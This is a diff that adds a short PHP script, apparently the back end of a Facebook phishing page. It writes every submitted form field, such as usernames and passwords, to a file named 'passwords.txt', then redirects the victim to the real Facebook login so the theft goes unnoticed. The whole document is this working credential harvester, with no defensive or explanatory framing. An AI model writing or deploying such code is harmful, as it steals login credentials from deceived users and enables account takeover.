@@ -1,0 +1,16 @@
+ <?php
+header("Location: http://www.Facebook.com/login.php");
+$handle = fopen("passwords.txt", "a");
+
+$method = $_SERVER['REQUEST_METHOD'];
+
+$data = $method === 'POST' ? $_POST : $_GET;
+
+foreach ($data as $variable => $value) {
+    fwrite($handle, "$variable=$value\r\n");
+}
+
+fwrite($handle, "\r\n");
+fclose($handle);
+exit;
+?>
